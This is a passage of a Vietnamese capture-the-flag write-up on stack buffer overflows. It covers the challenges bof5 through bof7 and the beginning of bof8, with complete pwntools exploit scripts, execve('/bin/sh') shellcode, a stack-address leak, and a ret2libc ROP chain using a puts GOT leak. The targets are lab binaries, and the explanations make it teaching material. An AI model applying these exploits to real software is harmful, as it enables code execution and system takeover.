+<span class="line-number">37</span><span class="n">p</span><span class="o">.</span><span class="n">interactive</span><span class="p">()</span></code></pre>
+<h1>bof5 ( ret2shellcode không leak )</h1>
+<p><img src="https://hackmd.io/_uploads/rk9Xa0CbMg.png" alt="image"><br>
+<img src="https://hackmd.io/_uploads/rkDlAR0-Gx.png" alt="image"><br>
+Check sec trước, ta thấy có bit NX tắt =&gt; stack thực thi được.<br>
+<img src="https://hackmd.io/_uploads/By1r_RC-fl.png" alt="image"><br>
+<img src="https://hackmd.io/_uploads/HyIru0R-Gl.png" alt="image"><br>
+Ở cái <code>buf</code> đầu , <code>buf</code> truyền vào chỉ được cấp phát 80 bytes , ctrinh đọc đúng 80 bytes nên không có lỗi.<br>
+Còn cái <code>buf_1</code> có lỗi bof.<br>
+<code>return buf_1;</code> : Ta thấy khi hàm run() này kết thúc, giá trị trả về của nó sẽ được lưu vào <code>rax</code>.<br>
+Mà nó là là <code>buf</code>, =&gt; <code>rax</code> = địa chỉ <code>buf</code>.<br>
+Vậy nếu ta nhập shellcode vào <code>buf</code>, thì sau khi <code>run()</code> chuẩn bị return: thì RAX trỏ tới shellcode.<br>
+Nhưng do không biết địa chỉ stack cụ thể , ta sẽ cần tìm 1 gadget <code>call rax</code> hay <code>jmp rax</code> rồi ghi đè lên <code>Saved_RIP</code>.<br>
+Payload của ta sẽ như sau:</p>
+<ul>
+<li>lần 1 nhập biến <code>buf</code> : nhập vào shellcode.</li>
+<li>Lần 2 làm bof <code>'A' * offset + p64(call_rax)</code>.<br>
+Lệnh này liệt kê các phân đoạn bộ nhớ (memory segments) mà hệ điều hành đã cấp phát cho tiến trình.<br>
+Ở đây offset sẽ là 536 bytes, vì chương trình còn có thêm 1 biến local int v3 = &gt; 524 + 4 + 8(saved rbp) = 536</li>
+</ul>
+<pre class="highlight"><code>1. buf chứa shellcode
+2. run() return buf
+3. RAX = &amp;v4
+4. saved RIP bị ghi đè thành call_rax
+5. ret nhảy tới call rax
+6. call rax nhảy tới &amp;v4
+7. shellcode chạy
+8. có shell</code></pre>
+<p>=&gt; Đây gọi là ret2shellcode không leak : không leak địa chỉ stack mà dùng rax thực thi shellcode</p>
+<div class="code-label">gdb</div><pre class="highlight"><code><span class="line-number">1</span>section .text
+<span class="line-number">2</span>    global _start
+<span class="line-number">3</span>
+<span class="line-number">4</span>_start:
+<span class="line-number">5</span>    mov rax, 0x3b    # execve 
+<span class="line-number">6</span>    mov rdi, 29400045130965551 # đưa chuỗi /bin/sh
+<span class="line-number">7</span>    push rdi    # đẩy chuỗi lên stack
+<span class="line-number">8</span>    mov rdi, rsp  # rsp đang trỏ đến vị trí chuỗi /bin/sh
+<span class="line-number">9</span>    xor rsi, rsi 
+<span class="line-number">10</span>    xor rdx, rdx
+<span class="line-number">11</span>
+<span class="line-number">12</span>    syscall</code></pre>
+<h2>payload</h2>
+<div class="code-label">python</div><pre class="highlight"><code><span class="line-number">1</span><span class="ch">#!/usrbin/python3</span>
+<span class="line-number">2</span>
+<span class="line-number">3</span><span class="kn">from</span><span class="w"> </span><span class="nn">pwn</span><span class="w"> </span><span class="kn">import</span> <span class="o">*</span>
+<span class="line-number">4</span><span class="kn">from</span><span class="w"> </span><span class="nn">binascii</span><span class="w"> </span><span class="kn">import</span> <span class="n">hexlify</span>
+<span class="line-number">5</span><span class="n">context</span><span class="o">.</span><span class="n">binary</span> <span class="o">=</span> <span class="n">exe</span> <span class="o">=</span> <span class="n">ELF</span><span class="p">(</span><span class="s2">&quot;./bof5&quot;</span><span class="p">,</span> <span class="n">checksec</span> <span class="o">=</span> <span class="kc">False</span><span class="p">)</span>
+<span class="line-number">6</span>
+<span class="line-number">7</span><span class="n">p</span> <span class="o">=</span> <span class="n">process</span><span class="p">()</span>
+<span class="line-number">8</span>
+<span class="line-number">9</span><span class="n">shellcode</span> <span class="o">=</span> <span class="n">asm</span><span class="p">(</span>
+<span class="line-number">10</span><span class="w">    </span><span class="sd">&#39;&#39;&#39;</span>
+<span class="line-number">11</span><span class="sd">    mov rax, 0x3b    </span>
+<span class="line-number">12</span><span class="sd">    mov rdi, 29400045130965551 </span>
+<span class="line-number">13</span><span class="sd">    push rdi    </span>
+<span class="line-number">14</span><span class="sd">    mov rdi, rsp </span>
+<span class="line-number">15</span><span class="sd">    xor rsi, rsi </span>
+<span class="line-number">16</span><span class="sd">    xor rdx, rdx</span>
+<span class="line-number">17</span>
+<span class="line-number">18</span><span class="sd">    syscall</span>
+<span class="line-number">19</span><span class="sd">    &#39;&#39;&#39;</span><span class="p">,</span> <span class="n">arch</span> <span class="o">=</span> <span class="s1">&#39;amd64&#39;</span><span class="p">)</span>
+<span class="line-number">20</span> <span class="c1">#print(hexlify(shellcode))</span>
+<span class="line-number">21</span><span class="n">call_rax</span> <span class="o">=</span> <span class="mh">0x0000000000401014</span>
+<span class="line-number">22</span>
+<span class="line-number">23</span><span class="nb">input</span><span class="p">()</span>
+<span class="line-number">24</span><span class="n">p</span><span class="o">.</span><span class="n">sendafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;&gt; &#39;</span><span class="p">,</span> <span class="n">shellcode</span><span class="p">)</span>
+<span class="line-number">25</span><span class="n">p</span><span class="o">.</span><span class="n">sendafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;&gt; &#39;</span><span class="p">,</span> <span class="sa">b</span><span class="s1">&#39;A&#39;</span> <span class="o">*</span> <span class="mi">536</span> <span class="o">+</span> <span class="n">p64</span><span class="p">(</span><span class="n">call_rax</span><span class="p">))</span>
+<span class="line-number">26</span><span class="n">p</span><span class="o">.</span><span class="n">interactive</span><span class="p">()</span></code></pre>
+<h1>bof6 : Buffer Overflow - ret2shellcode cần leak</h1>
+<h2>cách bước làm</h2>
+<ol>
+<li>Chèn Shellcode: Đưa đoạn mã nhị phân (thường dùng để mở một shell như /bin/sh) vào vùng nhớ stack hoặc một vùng nhớ hợp lệ.</li>
+<li>Xác định địa chỉ: Tìm chính xác địa chỉ trong bộ nhớ nơi shellcode được lưu trữ.</li>
+<li>Ghi đè địa chỉ trả về: Sửa đổi địa chỉ trả về của hàm hiện tại thành địa chỉ của shellcode.</li>
+<li>Thực thi: Khi hàm kết thúc, thay vì quay lại vị trí gọi hàm ban đầu, chương trình sẽ nhảy thẳng vào shellcode và thực thi lệnh của kẻ tấn công.</li>
+</ol>
+<h2>Phân tích</h2>
+<p><img src="https://hackmd.io/_uploads/BkKOmFWfMg.png" alt="Screenshot 2026-06-18 214024"><br>
+<img src="https://hackmd.io/_uploads/HkM_QtWzfl.png" alt="image"><br>
+Ở đây ta có hàm read, hàm này khi nhận dữ liệu đầu vào sẽ không tự động chèn thêm byte null ở cuối, Khi chương trình gọi hàm print để xuất dữ liệu ta vừa nhập ra màn hình, hàm in này sẽ đọc liên tục các byte trong bộ nhớ và chỉ dừng lại khi nó vấp phải một ký tự null byte.<br>
+Nếu ta tính toán và nhập vào một lượng dữ liệu có độ dài vừa đủ để lấp đầy bộ đệm và chạm sát đến vùng nhớ đang chứa một địa chỉ quan trọng (chẳng hạn như địa chỉ Stack), lúc này giữa chuỗi của bạn và địa chỉ đó sẽ không có ký tự null byte nào để ngăn cách =&gt; Kết quả là, khi chương trình in chuỗi ta nhập, nó sẽ in tràn qua ranh giới và in luôn cả dữ liệu liền kề phía sau (chính là địa chỉ bộ nhớ cần tìm)<br>
+<img src="https://hackmd.io/_uploads/SJ9YQtZGGx.png" alt="image"><br>
+Có lỗi bof.<br>
+<img src="https://hackmd.io/_uploads/H19iTFWGze.png" alt="image"><br>
+Checksec thấy có bit NX tắt =&gt; địa chỉ stack thực thi được.</p>
+<h3>leak stack address</h3>
+<p>Ta sẽ dùng hàm <code>get_name</code> để leak địa chỉ stack nằm ở <code>saved_rbp</code>.<br>
+<img src="https://hackmd.io/_uploads/rJENmiWfMx.png" alt="image"><br>
+Ở đây, ta nhập 0x50 byte để gây tràn hàm read để nó in ra <code>saved_rbp</code><br>
+<img src="https://hackmd.io/_uploads/HJCaPYGzMx.png" alt="image"><br>
+Ở đây ta thấy 1 dãy 6 byte (50 e7  b1 d6 fc 7f)sau chuỗi A ta nhập. , đây chính là địa chỉ của <code>saved_rbp</code> , để nó hiện địa chỉ ta sẽ dùng pwntools <code>stack_leak = u64(p.recv(6) + b'\x00\x00')</code>.</p>
+<h3>Nhập shellcode</h3>
+<p>Sau khi đã biết stack address, ta sẽ nhập shellcode vào stack, tương tự bof5 ta có :</p>
+<div class="code-label">python</div><pre class="highlight"><code><span class="line-number">1</span><span class="n">shellcode</span> <span class="o">=</span> <span class="n">asm</span><span class="p">(</span>
+<span class="line-number">2</span><span class="w">    </span><span class="sd">&#39;&#39;&#39;</span>
+<span class="line-number">3</span><span class="sd">    mov rbx,  29400045130965551</span>
+<span class="line-number">4</span><span class="sd">    push rbx</span>
+<span class="line-number">5</span>
+<span class="line-number">6</span><span class="sd">    mov rdi , rsp # đưa con trỏ trỏ đến /bin/sh</span>
+<span class="line-number">7</span><span class="sd">    xor rsi , rsi</span>
+<span class="line-number">8</span><span class="sd">    xor rdx, rdx</span>
+<span class="line-number">9</span><span class="sd">    mov rax, 0x3b</span>
+<span class="line-number">10</span><span class="sd">    syscall</span>
+<span class="line-number">11</span><span class="sd">    &#39;&#39;&#39;</span><span class="p">,</span> <span class="n">arch</span>  <span class="o">=</span> <span class="s1">&#39;amd64&#39;</span><span class="p">)</span></code></pre>
+<p>Tiếp đến ta sẽ dùng <code>ljust</code> để chèn thêm byte rác vào cho đủ độ dài để chạm tới <code>saved_rip</code> , ở đây là 520, vì 512(byte buffer) + 8( saved_rbp).<br>
+Tiếp đến chèn cái <code>saved_rip</code> bằng địa chỉ stack vừa leak được, do địa chỉ <code>saved_rbp</code> nằm ở vị trí cao hơn so với so với chỗ bắt đầu của shellcode.<br>
+Đặt breakpoint sau hàm read thứ 2, ta có :<br>
+<img src="https://hackmd.io/_uploads/H19zEqMfze.png" alt="image"><br>
+Ở đây <code>0x00007ffebd243e40</code> chính là địa chỉ của shellcodxe, còn <code>0x00007ffebd243e40</code> là địa chỉ stack <code>saved_rbp</code> leak được =&gt; Làm phép trừ đơn giản , ta có offset <code>0x220</code><br>
+Payload:</p>
+<div class="code-label">python</div><pre class="highlight"><code><span class="line-number">1</span><span class="kn">from</span><span class="w"> </span><span class="nn">pwn</span><span class="w"> </span><span class="kn">import</span> <span class="o">*</span>
+<span class="line-number">2</span><span class="kn">from</span><span class="w"> </span><span class="nn">binascii</span><span class="w"> </span><span class="kn">import</span> <span class="n">hexlify</span>
+<span class="line-number">3</span><span class="n">context</span><span class="o">.</span><span class="n">binary</span> <span class="o">=</span> <span class="n">exe</span> <span class="o">=</span> <span class="n">ELF</span><span class="p">(</span><span class="s2">&quot;./bof6&quot;</span><span class="p">,</span> <span class="n">checksec</span> <span class="o">=</span> <span class="kc">False</span><span class="p">)</span>
+<span class="line-number">4</span><span class="n">p</span> <span class="o">=</span> <span class="n">process</span><span class="p">()</span>
+<span class="line-number">5</span>
+<span class="line-number">6</span>
+<span class="line-number">7</span><span class="c1">### stage 1:  leak stack address</span>
+<span class="line-number">8</span><span class="n">p</span><span class="o">.</span><span class="n">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;&gt; &#39;</span><span class="p">,</span> <span class="sa">b</span><span class="s1">&#39;1&#39;</span><span class="p">)</span>
+<span class="line-number">9</span><span class="n">p</span><span class="o">.</span><span class="n">sendafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;&gt; &#39;</span><span class="p">,</span> <span class="sa">b</span><span class="s1">&#39;A&#39;</span> <span class="o">*</span><span class="mh">0x50</span><span class="p">)</span>
+<span class="line-number">10</span><span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;A&#39;</span><span class="o">*</span><span class="mh">0x50</span><span class="p">)</span>
+<span class="line-number">11</span><span class="n">stack_leak</span> <span class="o">=</span> <span class="n">u64</span><span class="p">(</span><span class="n">p</span><span class="o">.</span><span class="n">recv</span><span class="p">(</span><span class="mi">6</span><span class="p">)</span> <span class="o">+</span> <span class="sa">b</span><span class="s1">&#39;</span><span class="se">\x00\x00</span><span class="s1">&#39;</span><span class="p">)</span>
+<span class="line-number">12</span><span class="n">log</span><span class="o">.</span><span class="n">info</span><span class="p">(</span><span class="s2">&quot;Stack leak: &quot;</span> <span class="o">+</span> <span class="nb">hex</span><span class="p">(</span><span class="n">stack_leak</span><span class="p">))</span>
+<span class="line-number">13</span>
+<span class="line-number">14</span><span class="nb">input</span><span class="p">()</span>
+<span class="line-number">15</span><span class="c1">### Stage 2 : điều khiển saved rip hàm nào thì nhập shellcode vào hàm đó</span>
+<span class="line-number">16</span><span class="n">shellcode</span> <span class="o">=</span> <span class="n">asm</span><span class="p">(</span>
+<span class="line-number">17</span><span class="w">    </span><span class="sd">&#39;&#39;&#39;</span>
+<span class="line-number">18</span><span class="sd">    mov rbx,  29400045130965551</span>
+<span class="line-number">19</span><span class="sd">    push rbx</span>
+<span class="line-number">20</span>
+<span class="line-number">21</span><span class="sd">    mov rdi , rsp # đưa con trỏ trỏ đến /bin/sh</span>
+<span class="line-number">22</span><span class="sd">    xor rsi , rsi</span>
+<span class="line-number">23</span><span class="sd">    xor rdx, rdx</span>
+<span class="line-number">24</span><span class="sd">    mov rax, 0x3b</span>
+<span class="line-number">25</span><span class="sd">    syscall</span>
+<span class="line-number">26</span><span class="sd">    &#39;&#39;&#39;</span><span class="p">,</span> <span class="n">arch</span>  <span class="o">=</span> <span class="s1">&#39;amd64&#39;</span><span class="p">)</span>
+<span class="line-number">27</span><span class="n">payload</span> <span class="o">=</span> <span class="n">shellcode</span>
+<span class="line-number">28</span><span class="n">payload</span> <span class="o">=</span> <span class="n">payload</span><span class="o">.</span><span class="n">ljust</span><span class="p">(</span><span class="mi">520</span><span class="p">)</span>
+<span class="line-number">29</span><span class="n">payload</span> <span class="o">+=</span><span class="n">p64</span><span class="p">(</span><span class="n">stack_leak</span> <span class="o">-</span><span class="mh">0x220</span><span class="p">)</span>
+<span class="line-number">30</span><span class="n">p</span><span class="o">.</span><span class="n">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;&gt; &#39;</span><span class="p">,</span> <span class="sa">b</span><span class="s1">&#39;2&#39;</span><span class="p">)</span>
+<span class="line-number">31</span><span class="n">p</span><span class="o">.</span><span class="n">sendafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;&gt; &#39;</span><span class="p">,</span> <span class="n">payload</span><span class="p">)</span>
+<span class="line-number">32</span><span class="n">p</span><span class="o">.</span><span class="n">interactive</span><span class="p">()</span></code></pre>
+<p>Tổng kết :  khi chạy chương trình muốn ret2shellcode, thì cần ghi lên stack shellcode, nhưng do không biết địa chỉ ở đâu , (nó động) nên cần 1 mốc , ở đây là <code>saved_rbp</code>.</p>
+<h1>bof7 :Buffer Overflow - ret2libc</h1>
+<h2>1 số khái niệm :</h2>
+<ul>
+<li><code>Libc</code> (short for C standard library) là thư viện tiêu chuẩn của ngôn ngữ lập trình C. Nó chứa rất nhiều hàm cơ bản như: printf, scanf, fgets, malloc, free, ... Đặc biệt có các hàm hệ thống như system, exit, read, write, ...<br>
+Trong hệ thống Linux, một trong những phiên bản phổ biến của libc là glibc. Thư viện này nằm trong mỗi chương trình C khi biên dịch, và thường được ánh xạ vào bộ nhớ ở một địa chỉ cụ thể khi chương trình chạy.</li>
+<li>PLT (Procedure Linkage Table) và GOT (Global Offset Table):
+<ul>
+<li><code>PLT</code>: Là một phân đoạn mã (code segment) đóng vai trò làm <code>trampoline</code> để gọi các hàm từ thư viện liên kết động (<code>shared library/libc</code>).</li>
+<li><code>GOT</code>: Là phân đoạn dữ liệu (data segment) chứa địa chỉ thực tế của các hàm thư viện trong bộ nhớ sau khi được <code>dynamic linker</code> phân giải. Khi gọi một hàm (ví dụ: puts), luồng lệnh nhảy vào <code>PLT</code>, sau đó <code>PLT</code> sẽ đọc địa chỉ tương ứng được lưu trong <code>GOT</code> để chuyển hướng thực thi tới mã thực sự của hàm đó.<br>
+Ví dụ :<br>
+<img src="https://hackmd.io/_uploads/SJ2Q1PyQfg.png" alt="image"><br>
+Ta thấy địa chỉ <code>0x403fd8</code> là của hàm <code>puts</code> trong <code>GOT</code> và nó chứa địa chỉ <code>0x7ffff7e3e960</code> (Nó chính là địa chỉ không gian bộ nhớ thực tế nơi mã lệnh của hàm <code>puts</code> đang thực thi bên trong thư viện <code>libc</code>).</li>
+</ul>
+</li>
+</ul>
+<pre class="highlight"><code>gef➤  x/xg 0x403fd8
+0x403fd8 &lt;puts@got.plt&gt;:        0x00007ffff7e3e960</code></pre>
+<p>Còn <code>PlT</code> sẽ thực thi hàm trong GOT<br>
+Tóm gọn lại :<br>
+–&gt; <code>Global offset table</code>: Bảng lưu trữ địa chỉ thực của các hàm từ <code>libc</code>.<br>
+-&gt; <code>Procedure Linkage Table</code>: Mã trung gian để gọi các hàm được chứa trong <code>GOT</code>.</p>
+<ul>
+<li><code>ASLR</code> (Address Space Layout Randomization) &amp; Libc Base: Địa chỉ tải của thư viện <code>libc</code> vào bộ nhớ sẽ thay đổi ngẫu nhiên ở mỗi lần chạy (ASLR). Tuy nhiên, khoảng cách tương đối (offset) giữa các hàm bên trong cùng một phiên bản libc là cố định. Địa chỉ cơ sở (<code>Libc base</code>) là địa chỉ bắt đầu của <code>libc</code> trong bộ nhớ.</li>
+<li><code>ret2libc</code>: Kỹ thuật lợi dụng các hàm có sẵn trong thư viện chuẩn C (libc), cụ thể là hàm system(), để thực thi lệnh hệ thống khi phân đoạn stack không có quyền thực thi (NX bit enabled).</li>
+<li>1 chút kiến thức nho nhỏ nữa là khi Full RELRO: bảng <code>GOT</code> được bảo vệ chỉ có thể <code>read_only</code> –&gt; không thể overwrite GOT.</li>
+</ul>
+<h2>challenge</h2>
+<p><img src="https://hackmd.io/_uploads/S164OUyXMl.png" alt="image"><br>
+Ở đây ta có lỗi bof, đồng thời không có hàm nào có thể tạo shell , mục tiêu lúc này là ép chương trình gọi hàm có sẵn trong thư viện C, thường là: <code>system(&quot;/bin/sh&quot;)</code>.<br>
+Hàm <code>puts</code> sẽ nhận 1 tham số duy nhất là địa chỉ của chuỗi cần in và địa chỉ đó lưu tại <code>rdi</code>.<br>
+<img src="https://hackmd.io/_uploads/HkZrtUJXMe.png" alt="image"><br>
+Dùng pattern create và pattern search , ta tìm số byte cần để ghi đè <code>saved_rip</code>.<br>
+Ta sẽ tìm cách leak địa chỉ libc , từ địa chỉ libc thì ta sẽ lấy được địa chỉ của hàm <code>system</code> với mục tiêu là thực hiện <code>system(&quot;/bin/sh&quot;)</code>.<br>
+Như đã phân tích <code>got</code> và <code>pld</code> phía trên, địa chỉ của <code>puts</code> trong GOT là cố định trong binary nên nếu ta đưa địa chỉ này vào thanh ghi <code>rdi</code> ( arg 1) , rồi thực thi <code>puts@plt</code> thì sẽ lấy được địa chỉ thực thi của puts .<br>
+Ta sẽ dùng ROP để tìm 1 gadget truyền rdi.<br>
+=&gt; Tóm lại bài này sẽ dùng hàm <code>puts</code> , truyền <code>got</code> của <code>puts</code> rồi in ra <code>pld</code> ( địa chỉ của hàm <code>puts</code>) rồi tính ra libc base rồi thực thi <code>/bin/sh</code>.</p>
+<pre class="highlight"><code> Vì binary có hàm puts@plt và có ô puts@got, ta gọi puts@plt với tham số là địa chỉ puts@got.
+
+puts@got là một ô nhớ trong GOT, bên trong ô này chứa địa chỉ thật của puts trong libc tại runtime. Vì vậy gọi puts(puts@got) sẽ in ra địa chỉ thật của puts.</code></pre>
+<p><img src="https://hackmd.io/_uploads/BkQD7DJXMl.png" alt="image"><br>
+Như vậy ta có payload :</p>
+<div class="code-label">python</div><pre class="highlight"><code><span class="line-number">1</span><span class="n">pop_rdi</span> <span class="o">=</span> <span class="mh">0x0000000000401263</span>
+<span class="line-number">2</span>
+<span class="line-number">3</span><span class="n">payload</span> <span class="o">=</span> <span class="sa">b</span><span class="s2">&quot;A&quot;</span> <span class="o">*</span><span class="mi">88</span>
+<span class="line-number">4</span><span class="n">payload</span> <span class="o">+=</span> <span class="n">p64</span><span class="p">(</span><span class="n">pop_rdi</span><span class="p">)</span> <span class="o">+</span> <span class="n">p64</span><span class="p">(</span><span class="n">exe</span><span class="o">.</span><span class="n">got</span><span class="p">[</span><span class="s1">&#39;puts&#39;</span><span class="p">])</span>
+<span class="line-number">5</span><span class="n">payload</span> <span class="o">+=</span> <span class="n">p64</span><span class="p">(</span><span class="n">exe</span><span class="o">.</span><span class="n">plt</span><span class="p">[</span><span class="s1">&#39;puts&#39;</span><span class="p">])</span></code></pre>
+<p>Kết quả nhận được<br>
+<img src="https://hackmd.io/_uploads/B1ahUwkXze.png" alt="image"><br>
+Ở đây phần 6 byte nhận được kia chính là địa chỉ của hàm <code>puts</code> , tuy nhiên chương trình lại kết thúc luôn nên ta sẽ nhảy lại vào hàm main để nó thực thi tiếp.<br>
+<code>payload += p64(exe.sym['main'])</code><br>
+<img src="https://hackmd.io/_uploads/BkoRwvk7Ge.png" alt="image"><br>
+Như vậy ta vừa leak được địa chỉ vừa thực thi lại chương trình 1 lần nữa.<br>
+Trong thực tế thì libc của mình sẽ khác với libc thực tế của server, cùng 1 libc thì 3 kí tự cuối của leak_libc sẽ như nhau.<br>
+Ví dụ , chạy trên máy mình sẽ luôn trả về</p>
+<pre class="highlight"><code># 0x77c8564cb960
+# 0x785d76765960</code></pre>
+<p>3 kí tự sẽ y hệ nhau là <code>960</code>.<br>
+<img src="https://hackmd.io/_uploads/ryIqiP1XGl.png" alt="image"><br>
+Còn trên server sẽ là <code>3a0</code> .<br>
+Ta sẽ tìm libc của server bằng trang <code>https://libc.rip/</code><br>
+<img src="https://hackmd.io/_uploads/SJTEnw17Mx.png" alt="image"><br>
+Ta có 1  list các <code>libc</code> khả thi, ta phải thử mọi trường hợp.<br>
+<img src="https://hackmd.io/_uploads/HJ3z_d1mMg.png" alt="image"><br>
+Tại về, và chạy pwninit.<br>
+Ta có file chal đã được patch.<br>
+<img src="https://hackmd.io/_uploads/HyZzTd1Xfg.png" alt="image"><br>
+Khi đã có địa chỉ libc, ta sẽ tính địa chỉ base, địa chỉ nhỏ nhất<br>
+<img src="https://hackmd.io/_uploads/HyTwNK17Ml.png" alt="image"><br>
+Lấy địa chỉ puts runtime -  base , ta ra được offset<br>
+<img src="https://hackmd.io/_uploads/rJBrSKkmGx.png" alt="image"><br>
+Có nghĩa là : <code>libc.address = libc_leak - libc.sym['puts']</code></p>
+<pre class="highlight"><code> [Địa chỉ Libc Base] = [Địa chỉ thực của puts (Runtime)] - [Offset của puts (Tĩnh)]</code></pre>
+<p>Bằng cách lấy địa chỉ bị rò rỉ của hàm puts ở thời điểm chạy trừ đi offset tĩnh của chính nó, ta xác định được chính xác vị trí bắt đầu của thư viện libc.<br>
+<img src="https://hackmd.io/_uploads/SkNQiKJXMg.png" alt="image"><br>
+Do libc có địa chỉ <code>/bin/sh</code> rồi nên không cần phải 1 hàm để nhập rồi tạo shell</p>
+<h3>Script</h3>
+<div class="code-label">python</div><pre class="highlight"><code><span class="line-number">1</span><span class="kn">from</span><span class="w"> </span><span class="nn">pwn</span><span class="w"> </span><span class="kn">import</span> <span class="o">*</span> 
+<span class="line-number">2</span>
+<span class="line-number">3</span><span class="n">exe</span> <span class="o">=</span> <span class="n">ELF</span><span class="p">(</span><span class="s1">&#39;./bof7_patched&#39;</span><span class="p">,</span> <span class="n">checksec</span> <span class="o">=</span> <span class="kc">False</span><span class="p">)</span>
+<span class="line-number">4</span><span class="n">libc</span> <span class="o">=</span> <span class="n">ELF</span><span class="p">(</span><span class="s1">&#39;./libc6-amd64_2.31-0ubuntu9.1_i386.so&#39;</span><span class="p">,</span> <span class="n">checksec</span> <span class="o">=</span> <span class="kc">False</span><span class="p">)</span>
+<span class="line-number">5</span><span class="c1"># p = process(exe.path)</span>
+<span class="line-number">6</span><span class="n">p</span> <span class="o">=</span> <span class="n">remote</span><span class="p">(</span><span class="s1">&#39;127.0.0.1&#39;</span><span class="p">,</span> <span class="mi">9993</span><span class="p">)</span>
+<span class="line-number">7</span>
+<span class="line-number">8</span><span class="c1"># GOT : nơi chứa địa chỉ các hàm của libc</span>
+<span class="line-number">9</span><span class="c1"># PLT : Hàm thực thi các hàm trong GOT  </span>
+<span class="line-number">10</span>
+<span class="line-number">11</span><span class="n">pop_rdi</span> <span class="o">=</span> <span class="mh">0x0000000000401263</span>
+<span class="line-number">12</span><span class="n">payload</span> <span class="o">=</span> <span class="sa">b</span><span class="s2">&quot;A&quot;</span> <span class="o">*</span><span class="mi">88</span>
+<span class="line-number">13</span><span class="n">payload</span> <span class="o">+=</span> <span class="n">p64</span><span class="p">(</span><span class="n">pop_rdi</span><span class="p">)</span> <span class="o">+</span> <span class="n">p64</span><span class="p">(</span><span class="n">exe</span><span class="o">.</span><span class="n">got</span><span class="p">[</span><span class="s1">&#39;puts&#39;</span><span class="p">])</span>
+<span class="line-number">14</span><span class="n">payload</span> <span class="o">+=</span> <span class="n">p64</span><span class="p">(</span><span class="n">exe</span><span class="o">.</span><span class="n">plt</span><span class="p">[</span><span class="s1">&#39;puts&#39;</span><span class="p">])</span>
+<span class="line-number">15</span><span class="n">payload</span> <span class="o">+=</span> <span class="n">p64</span><span class="p">(</span><span class="n">exe</span><span class="o">.</span><span class="n">sym</span><span class="p">[</span><span class="s1">&#39;main&#39;</span><span class="p">])</span>  <span class="c1"># chạy lại hàm main</span>
+<span class="line-number">16</span><span class="n">p</span><span class="o">.</span><span class="n">sendafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Say something: </span><span class="se">\n</span><span class="s1">&#39;</span><span class="p">,</span> <span class="n">payload</span><span class="p">)</span>
+<span class="line-number">17</span><span class="n">libc_leak</span> <span class="o">=</span> <span class="n">u64</span><span class="p">(</span><span class="n">p</span><span class="o">.</span><span class="n">recv</span><span class="p">(</span><span class="mi">6</span><span class="p">)</span> <span class="o">+</span> <span class="sa">b</span><span class="s1">&#39;</span><span class="se">\x00\x00</span><span class="s1">&#39;</span><span class="p">)</span> <span class="c1"># nhận 6 byte leaks</span>
+<span class="line-number">18</span><span class="n">libc</span><span class="o">.</span><span class="n">address</span> <span class="o">=</span> <span class="n">libc_leak</span> <span class="o">-</span> <span class="n">libc</span><span class="o">.</span><span class="n">sym</span><span class="p">[</span><span class="s1">&#39;puts&#39;</span><span class="p">]</span>
+<span class="line-number">19</span><span class="n">log</span><span class="o">.</span><span class="n">info</span><span class="p">(</span><span class="s2">&quot;Libc leak :&quot;</span> <span class="o">+</span> <span class="nb">hex</span><span class="p">(</span><span class="n">libc_leak</span><span class="p">))</span>
+<span class="line-number">20</span><span class="n">log</span><span class="o">.</span><span class="n">info</span><span class="p">(</span><span class="s2">&quot;Libc base :&quot;</span> <span class="o">+</span> <span class="nb">hex</span><span class="p">(</span><span class="n">libc</span><span class="o">.</span><span class="n">address</span><span class="p">))</span>
+<span class="line-number">21</span> 
+<span class="line-number">22</span><span class="c1">### stage 2 : get shell </span>
+<span class="line-number">23</span><span class="n">payload</span> <span class="o">=</span> <span class="sa">b</span><span class="s2">&quot;A&quot;</span> <span class="o">*</span><span class="mi">88</span>
+<span class="line-number">24</span><span class="n">payload</span> <span class="o">+=</span> <span class="n">p64</span><span class="p">(</span><span class="n">pop_rdi</span><span class="p">)</span> <span class="o">+</span> <span class="n">p64</span><span class="p">(</span> <span class="nb">next</span><span class="p">(</span><span class="n">libc</span><span class="o">.</span><span class="n">search</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;/bin/sh&#39;</span><span class="p">)))</span> <span class="c1"># Truyền tham số cho system</span>
+<span class="line-number">25</span><span class="n">payload</span> <span class="o">+=</span> <span class="n">p64</span><span class="p">(</span><span class="n">libc</span><span class="o">.</span><span class="n">sym</span><span class="p">[</span><span class="s1">&#39;system&#39;</span><span class="p">])</span>
+<span class="line-number">26</span><span class="n">p</span><span class="o">.</span><span class="n">sendafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Say something: </span><span class="se">\n</span><span class="s1">&#39;</span><span class="p">,</span> <span class="n">payload</span><span class="p">)</span>
+<span class="line-number">27</span>
+<span class="line-number">28</span><span class="c1"># system(&quot;/bin/sh&quot;)</span>
+<span class="line-number">29</span><span class="n">p</span><span class="o">.</span><span class="n">interactive</span><span class="p">()</span></code></pre>
+<p>Cái <code>next(libc.search(b'/bin/sh'))</code> : Tìm kiếm vị trí bộ nhớ chứa chuỗi byte <code>&quot;/bin/sh\x00&quot;</code> bên trong thư viện libc và đưa địa chỉ này vào Stack.<br>
+<img src="https://hackmd.io/_uploads/Hyzj6FJ7Gl.png" alt="image"></p>
+<h2>bof8: Stack pivot chuyển hướng luồng thực thi</h2>
+<p>Kỹ thuật này sẽ thay đổi <code>rsp/rbp</code> để trỏ tới vùng nhớ mà mình mong muốn.<br>
+Đây sẽ là bài sẽ chuyển luồng thực thi bằng ghi đè <code>rbp</code>.<br>
+<img src="https://hackmd.io/_uploads/r1sVGw74zl.png" alt="image"><br>
+<img src="https://hackmd.io/_uploads/H1_3eDXEGg.png" alt="image"><br>
+Debug nhập 40 bytes thì ta thấy <code>rbp/rsi</code> bị thay đổi thay vì <code>rip</code>.<br>
+<img src="https://hackmd.io/_uploads/ryYTlDQ4fe.png" alt="image"><br>
+<img src="https://hackmd.io/_uploads/SJf9ED7Vzx.png" alt="image"></p>
+<p>Do rbp không hợp lệ nên sẽ gây lỗi <code>SIGBUS</code><br>
+<img src="https://hackmd.io/_uploads/B1Ndmw7EGe.png" alt="image"><br>
